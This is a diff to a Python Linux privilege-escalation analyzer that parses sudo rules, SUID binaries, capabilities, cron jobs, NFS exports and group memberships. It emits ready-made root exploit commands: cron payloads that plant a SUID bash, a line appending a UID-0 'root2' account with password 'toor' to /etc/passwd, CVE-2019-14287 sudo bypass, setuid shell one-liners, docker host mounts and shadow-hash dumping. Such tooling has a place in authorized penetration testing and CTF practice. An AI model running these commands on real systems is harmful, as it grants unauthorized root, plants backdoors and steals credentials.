@@ -22,30 +22,35 @@ SCORES: dict[str, int] = {
     "sudo-all": 100,            # sudo ALL, or NOPASSWD: ALL
     "writable-passwd": 98,      # /etc/passwd writable -> add a root user
     "sudo-gtfo": 96,            # sudo a binary with a known shell escape
+    "sudo-preload": 95,         # sudo keeps LD_PRELOAD / LD_LIBRARY_PATH
     "writable-sudoers": 95,     # /etc/sudoers(.d) writable
     "cron-writable": 94,        # a script a root cron job runs is writable by us
     "docker-group": 93,         # docker group = root via a container mount
     "writable-unit": 92,        # a systemd unit file is writable
     "lxd-group": 91,            # lxd/lxc group = root via a privileged container
     "caps-setuid": 90,          # cap_setuid/setgid on a shell-capable binary
+    "sudo-file": 89,            # sudo a binary that reads or writes any file
     "suid-gtfo": 88,            # SUID binary with a known shell escape
+    "suid-file": 87,            # SUID binary that reads or writes any file as root
     "shadow-readable": 86,      # /etc/shadow readable -> crack hashes offline
     "nfs-norootsquash": 82,     # exported share with no_root_squash
     "pwnkit": 78,               # pkexec present (CVE-2021-4034) - confirm the version
     "sudo-baron-samedit": 76,   # sudo in the CVE-2021-3156 range - confirm the version
     "disk-group": 72,           # disk group = raw read of the filesystem
+    "sudo-user": 74,            # sudo as another, non-root user
     "sudo-other": 70,           # a sudo entry we can't map to a known escape
+    "sudo-password": 64,        # sudo -l wants our password, so we couldn't look
     "ssh-key": 60,              # a readable private key to reuse
-    "sgid-gtfo": 58,            # SGID binary with a shell escape (group, not root)
+    "sgid-gtfo": 42,            # SGID binary with a shell escape (group, not root)
     "shadow-group": 56,         # shadow group = read the hashes
     "writable-ldso": 55,        # ld.so.conf(.d) writable -> library hijack
     "creds-config": 52,         # config files we can read that mention a password
+    "suid-limited": 50,         # SUID binary whose trick only works on some versions
     "suid-unknown": 48,         # a non-standard SUID binary worth a look
     "history": 44,              # shell history that may hold passwords
     "adm-group": 40,            # adm group = read the logs
     "kernel-dirtypipe": 38,     # kernel in the Dirty Pipe range - confirm, then exploit
     "kernel-dirtycow": 35,      # old kernel: Dirty COW
-    "root-procs": 20,           # things running as root (watch for a hidden cron)
 }
 
 
@@ -62,10 +67,13 @@ class PrivescResult:
     findings: list[Finding] = field(default_factory=list)
     leads: list[Lead] = field(default_factory=list)
     checked_clean: list[str] = field(default_factory=list)  # checks that found nothing
+    not_checked: list[str] = field(default_factory=list)    # checks the target didn't let us do
 
 
 class _Collector:
-    def __init__(self) -> None:
+    def __init__(self, target: str = "TARGET_IP") -> None:
+        self.target = target  # for commands run from the attacking machine
+        self.skipped: list[str] = []
         self.findings: list[Finding] = []
         self.leads: list[Lead] = []
 
@@ -78,79 +86,104 @@ class _Collector:
 
 # --------------------------------------------------------------------------- sudo
 
-_SUDO_ALL = re.compile(r"\(ALL(\s*:\s*ALL)?\)\s+(NOPASSWD:\s*)?ALL\b")
 _SUDO_ENTRY = re.compile(r"^\s*\(([^)]*)\)\s+(.*)$")
-_SUDO_TAGS = ("NOPASSWD:", "PASSWD:", "SETENV:", "NOSETENV:", "NOEXEC:", "EXEC:")
+_SUDO_TAG = re.compile(r"\b(?:NOPASSWD|PASSWD|SETENV|NOSETENV|NOEXEC|EXEC|LOG_INPUT|LOG_OUTPUT):")
 
 
-def _sudo_commands(lines: list[str]) -> list[tuple[str, bool, bool]]:
-    """(binary_path, nopasswd, constrained) for each command the user may run.
+@dataclass
+class SudoRule:
+    runas: str      # "root", or the other user the command runs as
+    binary: str     # absolute path, or "ALL"
+    args: str       # fixed arguments ("" = you choose them)
+    nopasswd: bool
 
-    *constrained* means the entry fixes arguments after the binary (e.g.
-    `systemctl restart apache2`), so a generic GTFOBins shell escape usually
-    does not apply - you can't change the arguments.
-    """
-    out: list[tuple[str, bool, bool]] = []
+
+def sudo_rules(lines: list[str]) -> list[SudoRule]:
+    out: list[SudoRule] = []
     for line in lines:
         m = _SUDO_ENTRY.match(line)
-        spec = m.group(2) if m else (line.strip() if line.strip().startswith("/") else "")
-        if not spec:
+        if not m:
             continue
-        nopass = "NOPASSWD:" in spec
-        for tag in _SUDO_TAGS:
-            spec = spec.replace(tag, " ")
-        for command in spec.split(","):
-            tokens = command.split()
-            if not tokens or not tokens[0].startswith("/"):
-                continue
-            args = tokens[1:]
-            # A lone binary, or one whose only "argument" is a wildcard, is unconstrained.
-            constrained = bool(args) and args != ["*"]
-            out.append((tokens[0], nopass, constrained))
+        users = [u.strip() for u in m.group(1).split(":")[0].split(",")]
+        runas = "root" if {"root", "ALL"} & set(users) else users[0]
+        if "!root" in users:
+            runas = "ALL,!root"
+        nopasswd = "NOPASSWD:" in m.group(2)
+        for command in _SUDO_TAG.sub(" ", m.group(2)).split(","):
+            binary, _, args = command.strip().partition(" ")
+            if binary == "ALL" or binary.startswith("/"):
+                out.append(SudoRule(runas, binary, "" if args.strip() == "*" else args.strip(), nopasswd))
     return out
 
 
 def _check_sudo(f: Facts, c: _Collector) -> None:
     lines = f.lines("sudo")
-    if not lines:
-        return
-    if _SUDO_ALL.search("\n".join(lines)):
-        c.finding("sudo", "sudo: full root access", "high",
-                  "This user may run any command as root via sudo.")
-        c.lead("sudo-all", "sudo gives you a root shell",
-                "This user can run anything as root.", "sudo -i")
+    if "##password-required" in lines:
+        c.skipped.append("sudo rights: `sudo -l` needs this user's password. Run it yourself if you know it.")
+        c.lead("sudo-password", "Run sudo -l yourself",
+               "sudo asked for a password, so its rules aren't in this report. If you know this user's "
+               "password, this is the first thing to look at.", "sudo -l")
         return
 
-    seen: set[str] = set()
-    for binary, nopass, constrained in _sudo_commands(lines):
-        if binary in seen:
+    kept = next((v for v in ("LD_PRELOAD", "LD_LIBRARY_PATH")
+                 for ln in lines if "env_keep" in ln and v in ln), "")
+    rules = sudo_rules(lines)
+    if kept and any(r.runas == "root" for r in rules):
+        c.finding("sudo", f"sudo keeps {kept}", "high",
+                  f"sudo passes {kept} through, so any command you may run as root can be made to load "
+                  "your own shared library.")
+        c.lead("sudo-preload", f"sudo keeps {kept} -> root shell",
+               f"Build a small shared library that starts a shell, then set {kept} on any command sudo allows.",
+               "sudo -l")
+
+    seen: set[tuple[str, str]] = set()
+    for r in rules:
+        if (r.runas, r.binary) in seen:
             continue
-        seen.add(binary)
-        base = gtfobins.basename(binary)
-        prefix = "NOPASSWD " if nopass else ""
-        gt = gtfobins.lookup(binary)
-        if gt and gt.sudo and not constrained:
-            c.finding("sudo", f"sudo: {prefix}{base}", "high",
-                      f"You can run `{binary}` via sudo, and it has a known shell escape. "
-                      f"{gt.note or ''}".strip(), {"url": gt.url})
-            c.lead("sudo-gtfo", f"sudo {base} -> root shell",
-                   f"{binary} can run other commands, so sudo makes it a root shell. See {gt.url}",
-                   f"sudo {binary}")
-        elif gt and gt.sudo and constrained:
-            c.finding("sudo", f"sudo: {prefix}{base} (fixed arguments)", "medium",
-                      f"You can run `{binary}` via sudo, but the arguments are fixed, so the usual "
-                      f"{base} shell escape doesn't directly apply. Look for a $PATH hijack, a "
-                      "config/file it reads that you control, or a wildcard.", {"url": gt.url})
-            c.lead("sudo-other", f"sudo {base} (args fixed) - look closer",
-                   f"sudo lets you run {binary} with fixed args; check for a PATH hijack or a file "
-                   "it reads that you can write.", f"sudo {binary}")
+        seen.add((r.runas, r.binary))
+        base = gtfobins.basename(r.binary)
+        tag = ", no password" if r.nopasswd else ""
+        full = f"{r.binary} {r.args}".strip()
+
+        if r.runas == "ALL,!root":
+            c.finding("sudo", f"sudo: {base} as anyone except root", "medium",
+                      "sudo before 1.8.28 has a bug (CVE-2019-14287) where user ID -1 gets past `!root`.")
+            c.lead("sudo-user", f"sudo {base} as anyone but root",
+                   "Try CVE-2019-14287 if sudo is older than 1.8.28; otherwise run it as another user.",
+                   f"sudo -u#-1 {'/bin/bash' if r.binary == 'ALL' else full}")
+        elif r.runas != "root":
+            c.finding("sudo", f"sudo: {base} as {r.runas}{tag}", "medium",
+                      f"You can run `{full}` as `{r.runas}`. That isn't root, but {r.runas} may have more rights.")
+            c.lead("sudo-user", f"Become {r.runas} with sudo {base}",
+                   f"This runs as {r.runas}, not root. Move to that user, then run privesc again.",
+                   f"sudo -u {r.runas} {'/bin/bash' if r.binary == 'ALL' else full}")
+        elif r.binary == "ALL":
+            c.finding("sudo", f"sudo: any command as root{tag}", "high", "This user may run anything as root.")
+            c.lead("sudo-all", "sudo gives you a root shell", "This user can run anything as root.", "sudo -i")
         else:
-            c.finding("sudo", f"sudo: {prefix}{base}", "medium",
-                      f"You can run `{binary}` via sudo. No canned escape - check what it "
-                      "reads, writes or executes, and whether you control its input.")
-            c.lead("sudo-other", f"sudo {base} - look for a way in",
-                   f"You can run {binary} as root; see if it reads a file you control, "
-                   "writes somewhere useful, or runs a sub-command.", f"sudo {binary}")
+            _sudo_binary(c, r, base, tag, full)
+
+
+_EFFECT = {"shell": "root shell", "write": "write any file as root", "read": "read any file as root"}
+
+
+def _sudo_binary(c: _Collector, r: SudoRule, base: str, tag: str, full: str) -> None:
+    gt = gtfobins.lookup(r.binary)
+    if gt and gt.sudo and not r.args:
+        what = _EFFECT[gt.sudo]
+        c.finding("sudo", f"sudo: {base} as root{tag}", "high",
+                  f"You can run `{r.binary}` as root with any arguments: {what}.", {"url": gt.url})
+        c.lead("sudo-gtfo" if gt.sudo == "shell" else "sudo-file", f"sudo {base} -> {what}",
+               f"You can run {r.binary} as root{tag}, with any arguments. The Sudo section of that page has "
+               "the command.", gt.url)
+        return
+    fixed = " The arguments are fixed, so the usual tricks don't apply directly." if r.args else ""
+    c.finding("sudo", f"sudo: {base} as root{tag}", "medium",
+              f"You can run `{full}` as root.{fixed} Check what it reads, writes or runs, and whether you "
+              "control any of that.")
+    c.lead("sudo-other", f"sudo {base} as root - look for a way in",
+           f"You can run it as root.{fixed} See whether it uses a file you can change.",
+           f"ls -l {r.binary}")
 
 
 # --------------------------------------------------------------------------- suid / sgid
@@ -171,13 +204,16 @@ def _check_suid(f: Facts, c: _Collector) -> None:
         if base in gtfobins.COMMON_SUID:
             continue
         gt = gtfobins.lookup(path)
-        if gt and gt.suid:
-            c.finding("suid", f"SUID: {base}", "high",
-                      f"`{path}` is SUID-root and has a known shell escape. {gt.note or ''}".strip(),
-                      {"url": gt.url})
-            c.lead("suid-gtfo", f"SUID {base} -> root shell",
-                   f"{path} runs as root because it's SUID, and it can spawn a shell. See {gt.url}",
-                   f"{path}  # see GTFOBins for the exact SUID invocation")
+        if gt and gt.suid == "limited":
+            c.finding("suid", f"SUID: {base}", "medium",
+                      f"`{path}` is SUID. The known trick only works on some versions.", {"url": gt.url})
+            c.lead("suid-limited", f"SUID {base} - may give a root shell",
+                   f"{path} is SUID, but the trick only works on some versions.", gt.url)
+        elif gt and gt.suid:
+            what = _EFFECT[gt.suid]
+            c.finding("suid", f"SUID: {base}", "high", f"`{path}` is SUID: {what}.", {"url": gt.url})
+            c.lead("suid-gtfo" if gt.suid == "shell" else "suid-file", f"SUID {base} -> {what}",
+                   f"{path} runs as its owner, normally root. The SUID section of that page has the command.", gt.url)
         else:
             unusual.append(path)
     if unusual:
@@ -197,14 +233,14 @@ def _check_sgid(f: Facts, c: _Collector) -> None:
         if base in gtfobins.COMMON_SUID:
             continue
         gt = gtfobins.lookup(path)
-        if gt and gt.suid:
+        if gt and gt.suid == "shell":
             c.finding("sgid", f"SGID: {base}", "low",
                       f"`{path}` is SGID and has a shell escape - this gets you the file's *group*, "
                       "not root, but a privileged group (shadow, disk) can still matter.",
                       {"url": gt.url})
             c.lead("sgid-gtfo", f"SGID {base} -> group shell",
                    f"{path} runs as its group; useful if that group is privileged. See {gt.url}",
-                   f"{path}")
+                   f"ls -l {path}")
 
 
 # --------------------------------------------------------------------------- capabilities
@@ -214,9 +250,10 @@ _CAP_READ = ("cap_dac_override", "cap_dac_read_search")
 
 
 def _check_caps(f: Facts, c: _Collector) -> None:
+    if "##no-getcap" in f.lines("caps"):
+        c.skipped.append("capabilities: getcap isn't installed on the target.")
+        return
     for line in f.lines("caps"):
-        if line.startswith("##"):
-            continue
         path = line.split()[0] if line.split() else ""
         low = line.lower()
         base = gtfobins.basename(path)
@@ -232,6 +269,9 @@ def _check_caps(f: Facts, c: _Collector) -> None:
             c.finding("caps", f"Capability: {base} has {_named_cap(low, _CAP_READ)}", "medium",
                       f"`{line.strip()}` - this bypasses file read (or read/write) permissions, so "
                       "you can read /etc/shadow or other protected files.")
+            if gtfobins.lookup(path):
+                c.lead("suid-file", f"{base} can read any file", f"{path} has {_named_cap(low, _CAP_READ)}, so it "
+                       "ignores file permissions. Use it to read /etc/shadow.", f"getcap {path}")
 
 
 def _named_cap(low: str, caps: tuple[str, ...]) -> str:
@@ -241,26 +281,44 @@ def _named_cap(low: str, caps: tuple[str, ...]) -> str:
 def _cap_hint(base: str, path: str) -> str:
     if base.startswith("python"):
         return f"{path} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'"
+    if base in ("vim", "vim.basic", "view"):
+        shell = 'os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'
+        return f"{path} -c ':py3 import os; os.setuid(0); {shell}'"
     if base == "perl":
         return f"{path} -e 'use POSIX; POSIX::setuid(0); exec \"/bin/sh\";'"
-    return f"{path}  # set UID to 0, then exec a shell"
+    return f"getcap {path}"
 
 
 # --------------------------------------------------------------------------- cron
 
 def _check_cron(f: Facts, c: _Collector) -> None:
-    writable = [p for p in f.marked("cron_scripts") + f.marked("cron_files") if p.writable]
-    for p in writable:
-        c.finding("cron", f"Writable cron script: {p.path}", "high",
-                  f"`{p.path}` runs from cron (often as root) and you can write to it. Append a "
-                  "reverse shell or a SUID-bash line and wait for the next run.")
-        c.lead("cron-writable", f"Edit {p.path} (runs from cron)",
-               "A script a root cron job runs is writable by you; what you add runs as root.",
-               f"echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> {p.path}")
+    payload = "cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash"
+    for p in f.marked("cron_scripts") + [x for x in f.marked("cron_files") if "/cron.d/" not in x.path]:
+        if p.writable:
+            c.finding("cron", f"Writable cron script: {p.path}", "high",
+                      f"Root runs `{p.path}` from cron and you can edit it.")
+            c.lead("cron-writable", f"Edit {p.path} (root runs it from cron)",
+                   "Anything added to it runs as root. If it's a shell script, wait for the next run, then "
+                   "/tmp/rootbash -p", f"echo '{payload}' >> {p.path}")
+        elif p.mark == "N":
+            c.finding("cron", f"Missing cron script you can create: {p.path}", "high",
+                      f"Root's cron job runs `{p.path}`. It isn't there, and you can write to that folder.")
+            c.lead("cron-writable", f"Create {p.path} (root's cron looks for it)",
+                   "The script a root cron job runs doesn't exist, and you can create it. Wait for the next "
+                   "run, then /tmp/rootbash -p",
+                   f"printf '#!/bin/bash\\n{payload}\\n' > {p.path}; chmod +x {p.path}")
+    tables = [p for p in f.marked("cron_files") if "/cron.d/" in p.path]
+    tables += [p for p in f.marked("critical") if p.path == "/etc/crontab"]
+    for p in tables:
+        if p.writable:
+            c.finding("cron", f"Writable cron table: {p.path}", "high", f"You can add your own root job to `{p.path}`.")
+            c.lead("cron-writable", f"Add a root job to {p.path}",
+                   "Cron runs every line in this file as the user you name. Wait a minute, then /tmp/rootbash -p",
+                   f"echo '* * * * * root {payload}' >> {p.path}")
     # Surface the crontab so the report shows what runs, even when nothing is writable.
     crontab = f.lines("cron_crontab")
     if crontab:
-        c.finding("cron", "Root crontab", "info",
+        c.finding("cron", "System crontab", "info",
                   "Scheduled jobs. Look for scripts in writable paths, wildcards (tar/rsync "
                   "injection), or a PATH set to somewhere you can write.", {"lines": crontab})
 
@@ -275,13 +333,14 @@ def _check_critical(f: Facts, c: _Collector) -> None:
                       "You can add a root-UID account with a known password.")
             c.lead("writable-passwd", "Add a root user to /etc/passwd",
                    "/etc/passwd is writable, so you can append a UID-0 account you control.",
-                   "openssl passwd -1 -salt x pass  # then add  root2:HASH:0:0::/root:/bin/bash")
+                   "echo \"root2:$(openssl passwd -1 toor):0:0:root:/root:/bin/bash\" "
+                   ">> /etc/passwd; su root2  # password: toor")
         elif name == "/etc/shadow" and p.readable:
             c.finding("files", "/etc/shadow is readable", "high",
                       "You can read the password hashes and crack them offline with john/hashcat.")
             c.lead("shadow-readable", "Crack hashes from /etc/shadow",
                    "/etc/shadow is readable; unshadow it and run john.",
-                   "cat /etc/shadow  # then: unshadow passwd shadow > h; john h")
+                   "cat /etc/passwd /etc/shadow  # save both, then: unshadow passwd shadow > hashes; john hashes")
         elif name in ("/etc/sudoers",) and p.writable:
             c.finding("files", "/etc/sudoers is writable", "high",
                       "Grant yourself NOPASSWD: ALL.")
@@ -319,10 +378,10 @@ def _check_exports(f: Facts, c: _Collector) -> None:
             share = line.split()[0] if line.split() else "the share"
             c.finding("nfs", "NFS export with no_root_squash", "high",
                       f"`{line.strip()}` - mount it from a box where you're root, drop a SUID binary "
-                      "in it, and run that SUID binary here.", {"url": "https://gtfobins.github.io/"})
+                      "in it, and run that SUID binary here.")
             c.lead("nfs-norootsquash", f"Mount {share} and plant a SUID binary",
                    "no_root_squash means root on the client is root on the share.",
-                   f"# on your box:  mount -t nfs {f.hostname or '<ip>'}:{share} /mnt")
+                   f"sudo mount -t nfs {c.target}:{share} /mnt  # on your own machine")
 
 
 # --------------------------------------------------------------------------- groups
@@ -330,7 +389,7 @@ def _check_exports(f: Facts, c: _Collector) -> None:
 _GROUP_CHECKS = {
     "docker": ("docker-group", "high", "docker",
                "Members of the docker group can mount the host filesystem as root inside a container.",
-               "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"),
+               "docker images  # pick one it already has, then: docker run -v /:/mnt --rm -it IMAGE chroot /mnt sh"),
     "lxd": ("lxd-group", "high", "lxd",
             "The lxd/lxc group can launch a privileged container that mounts the host as root.",
             "# lxd init; import an alpine image; launch with security.privileged, mount / "),
@@ -366,7 +425,7 @@ def _check_creds(f: Facts, c: _Collector) -> None:
                   {"lines": keys})
         c.lead("ssh-key", "Reuse a readable SSH private key",
                "A private key readable by you may log in as its owner here or elsewhere.",
-               f"chmod 600 key; ssh -i key <user>@{f.hostname or 'target'}")
+               f"ls -l {keys[0]}; cat {keys[0]}")
     configs = f.lines("configs")
     if configs:
         c.finding("creds", "Config files mentioning a password", "medium",
@@ -375,7 +434,7 @@ def _check_creds(f: Facts, c: _Collector) -> None:
                   {"lines": configs})
         c.lead("creds-config", "Read configs for a reusable password",
                "Config files you can read mention a password; people reuse them for su/ssh.",
-               f"grep -ri password {configs[0].rsplit('/', 1)[0] if configs else '/var/www'} 2>/dev/null")
+               f"grep -i pass {configs[0]}")
     history = [p.path for p in f.marked("history") if p.readable]
     if history:
         c.finding("creds", "Readable shell history", "low",
@@ -400,17 +459,16 @@ def _ver_tuple(text: str) -> tuple[int, ...]:
 def _check_system(f: Facts, c: _Collector) -> None:
     sudo_v = f.meta.get("sudo_version", "")
     v = _ver_tuple(sudo_v)
-    # CVE-2021-3156 (Baron Samedit): sudo before 1.9.5p2, from 1.8.2. v is always
-    # (major, minor, patch, p) because _ver_tuple fills missing groups with 0.
-    baron = bool(v) and ((1, 8, 2) <= v[:3] < (1, 9, 5) or (v[:3] == (1, 9, 5) and v[3] < 2))
+    # CVE-2021-3156 (Baron Samedit): 1.8.2 to 1.8.31p2, and 1.9.0 to 1.9.5p1.
+    baron = (1, 8, 2) <= v[:3] <= (1, 8, 31) or (1, 9, 0) <= v[:3] < (1, 9, 5) or (v[:3] == (1, 9, 5) and v[3] < 2)
     if baron:
         c.finding("system", "sudo may be vulnerable to Baron Samedit (CVE-2021-3156)", "medium",
-                  f"Reported sudo version: {sudo_v}. Versions 1.8.2-1.9.5p1 are affected by a heap "
+                  f"Reported sudo version: {sudo_v}. Versions 1.8.2-1.8.31p2 and 1.9.0-1.9.5p1 have a heap "
                   "overflow that gives root. Many distros backported a fix, so confirm before relying on it.",
                   {"url": "https://github.com/blasty/CVE-2021-3156"})
         c.lead("sudo-baron-samedit", "Check sudo for Baron Samedit (CVE-2021-3156)",
                "The sudo version is in the vulnerable range; confirm with the check, then exploit.",
-               "sudoedit -s / 2>&1 | head  # a 'malloc' crash means likely vulnerable")
+               "sudoedit -s /  # error starting 'sudoedit:' = vulnerable, 'usage:' = patched")
 
     kernel = f.kernel
     kv = _ver_tuple(kernel)
@@ -451,12 +509,15 @@ _CHECKS = [
 ]
 
 
-def analyze(facts: Facts) -> PrivescResult:
+def analyze(facts: Facts, target: str = "TARGET_IP") -> PrivescResult:
     result = PrivescResult(facts=facts)
+    if facts.is_root:  # root can write everything, so every check would "find" something
+        return result
     for label, check in _CHECKS:
-        c = _Collector()
+        c = _Collector(target)
         check(facts, c)
-        if not c.findings and not c.leads:
+        result.not_checked.extend(c.skipped)
+        if not c.findings and not c.leads and not c.skipped:
             result.checked_clean.append(label)
         result.findings.extend(c.findings)
         result.leads.extend(c.leads)
